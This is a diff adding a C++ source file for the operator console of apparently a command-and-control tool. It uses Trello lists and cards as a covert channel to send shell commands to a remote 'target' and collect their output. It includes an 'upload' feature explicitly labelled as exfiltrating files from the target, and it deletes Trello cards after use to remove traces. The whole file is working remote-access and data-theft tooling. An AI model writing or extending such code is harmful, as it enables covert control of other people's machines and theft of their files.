@@ -1,0 +1,171 @@
+#include "session.h"
+#include "../config.h"
+#include "../common/http_utils.h"
+#include "../common/trello_api.h"
+#include "../common/file_transfer.h"
+
+#include <windows.h>
+#include <iostream>
+#include <thread>
+#include <chrono>
+#include <cstring>
+
+static std::string WaitForResult(const std::string& resListId, int timeoutSecs = 30) {
+    auto start = std::chrono::steady_clock::now();
+    while (true) {
+        std::string cmd, out;
+        if (FetchSingleResultForTarget(resListId, cmd, out)) {
+            return out;
+        }
+        auto now = std::chrono::steady_clock::now();
+        if (std::chrono::duration_cast<std::chrono::seconds>(now - start).count() > timeoutSecs)
+            return "";
+        std::this_thread::sleep_for(std::chrono::seconds(1));
+    }
+}
+
+void RunInteractiveSession(const std::string& targetKey,
+                           const std::string& cmdListId,
+                           const std::string& resListId,
+                           int pollIntervalSecs)
+{
+    PostCommandToTarget(cmdListId, "!session_start");
+    std::string sessionResp = WaitForResult(resListId, pollIntervalSecs * 2 + 10);
+    if (sessionResp.empty() ||
+        (sessionResp.find("Session started") == std::string::npos &&
+         sessionResp.find("already active") == std::string::npos))
+    {
+        std::cout << "[-] Failed to start session. Response: " << sessionResp << std::endl;
+        return;
+    } else if (sessionResp.find("already active") != std::string::npos) {
+        std::cout << "[+] Session was already active.\n";
+    } else {
+        std::cout << "[+] " << sessionResp << std::endl;
+    }
+
+    FetchAllResultsForTarget(resListId);
+
+    std::cout << "Type commands below. Use 'exit' to quit.\n";
+    std::cout << "Use 'upload <path>' to exfil a file from the target (chunked; auto-saved under downloads\\).\n";
+    while (true) {
+        std::cout << targetKey << " > ";
+        std::string cmd;
+        std::getline(std::cin, cmd);
+
+        if (cmd.empty()) continue;
+
+        if (cmd.rfind("!set_poll ", 0) == 0) {
+            try {
+                int secs = std::stoi(cmd.substr(10));
+                if (secs >= 1) {
+                    pollIntervalSecs = secs;
+                    PostCommandToTarget(cmdListId, "!set_poll " + std::to_string(secs));
+                }
+            } catch (...) {}
+        }
+
+        if (cmd == "exit" || cmd == "quit") {
+            PostCommandToTarget(cmdListId, "!session_stop");
+            std::this_thread::sleep_for(std::chrono::seconds(pollIntervalSecs * 2));
+            FetchAllResultsForTarget(resListId);
+            break;
+        }
+
+        if (cmd.rfind("upload ", 0) == 0) {
+            std::string cmdCardId = PostCommandToTarget(cmdListId, cmd);
+
+            std::string manifestDesc;
+            std::string resultCardId;
+            bool uploadFailed = false;
+            auto deadline = std::chrono::steady_clock::now() +
+                            std::chrono::seconds(pollIntervalSecs * 5 + 20);
+            while (std::chrono::steady_clock::now() < deadline) {
+                std::string listPath = "/1/lists/" + resListId + "/cards?filter=open";
+                std::string cardsJson = HttpGet(L"api.trello.com", BuildPath(listPath).c_str());
+                auto names = JsonExtractArrayStrings(cardsJson, "name");
+                auto descs = JsonExtractArrayStrings(cardsJson, "desc");
+                auto cardIds = JsonExtractArrayStrings(cardsJson, "id");
+                size_t count = names.size();
+                if (descs.size() < count) count = descs.size();
+                if (cardIds.size() < count) count = cardIds.size();
+                for (size_t i = 0; i < count; ++i) {
+                    if (!UploadResultNameMatches(names[i], cmd)) continue;
+
+                    std::string desc = UnescapeJson(descs[i]);
+                    if (desc.rfind("TRELLO_FILE_MANIFEST:", 0) == 0) {
+                        manifestDesc = desc;
+                        resultCardId = cardIds[i];
+                        break;
+                    }
+                    if (!desc.empty()) {
+                        std::cout << "[-] Upload failed: " << desc << "\n";
+                        HttpDelete(L"api.trello.com", BuildPath("/1/cards/" + cardIds[i]).c_str());
+                        uploadFailed = true;
+                        break;
+                    }
+                }
+                if (uploadFailed) break;
+                if (!manifestDesc.empty()) break;
+                std::this_thread::sleep_for(std::chrono::seconds(1));
+            }
+
+            if (!uploadFailed) {
+                if (manifestDesc.empty()) {
+                    std::cout << "[-] Upload timed out.\n";
+                    HttpDelete(L"api.trello.com", BuildPath("/1/cards/" + cmdCardId).c_str());
+                } else {
+                    std::cout << "\n[+] Upload complete.\n";
+                    std::cout << "Card ID: " << resultCardId << "\n";
+                    std::cout << "Manifest: " << manifestDesc << "\n";
+
+                    std::string originalName = JsonExtractString(
+                        manifestDesc.substr(std::strlen("TRELLO_FILE_MANIFEST:")),
+                        "originalName");
+                    if (originalName.empty())
+                        originalName = "uploaded_file.bin";
+
+                    CreateDirectoryA("downloads", NULL);
+                    std::string localPath = std::string("downloads\\") + originalName;
+                    std::cout << "[*] Downloading to " << localPath << "...\n";
+
+                    std::string dlError;
+                    if (DownloadCardFile(resultCardId, localPath, dlError)) {
+                        std::cout << "[+] Saved: " << localPath << "\n\n";
+                    } else {
+                        std::cout << "[-] Local download failed: " << dlError << "\n\n";
+                    }
+                }
+            }
+            if (!resultCardId.empty()) {
+                std::string deletePath = "/1/cards/" + resultCardId;
+                std::wstring wDeletePath = BuildPath(deletePath);
+                HttpDelete(L"api.trello.com", wDeletePath.c_str());
+            }
+            continue;
+        }
+
+        PostCommandToTarget(cmdListId, cmd);
+
+        const int maxTries = 5;
+        bool gotOutput = false;
+        for (int i = 0; i < maxTries; ++i) {
+            std::this_thread::sleep_for(std::chrono::seconds(pollIntervalSecs));
+            std::string listPath = "/1/lists/" + resListId + "/cards?filter=open";
+            std::wstring wListPath = BuildPath(listPath);
+            std::string cardsJson = HttpGet(L"api.trello.com", wListPath.c_str());
+            if (!cardsJson.empty()) {
+                auto cardIds = JsonExtractArrayStrings(cardsJson, "id");
+                if (!cardIds.empty()) {
+                    if (FetchAllResultsForTarget(resListId)) {
+                        gotOutput = true;
+                        break;
+                    }
+                }
+            }
+        }
+
+        if (!gotOutput) {
+            std::cout << "[!] No response after " << maxTries * pollIntervalSecs << " seconds." << std::endl;
+        }
+    }
+}
